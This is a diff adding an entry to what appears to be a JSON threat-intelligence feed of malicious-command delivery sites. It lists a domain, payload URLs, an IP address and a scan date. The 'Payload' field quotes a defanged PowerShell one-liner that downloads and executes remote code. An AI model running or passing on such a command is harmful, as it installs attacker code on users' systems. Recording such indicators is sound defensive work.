@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "bettinahuang.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "104.21.84.23"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxotlgmo17h50omlm0m5st7v",
+    "ScannedAt": "2026-12-15T14:52:05.422000+00:00"
+  },
+  {
     "UrlDomain": "domiciliation-auto-entrepreneur.com",
     "DeliveryUrl": [
       "ballardinteractive.com"
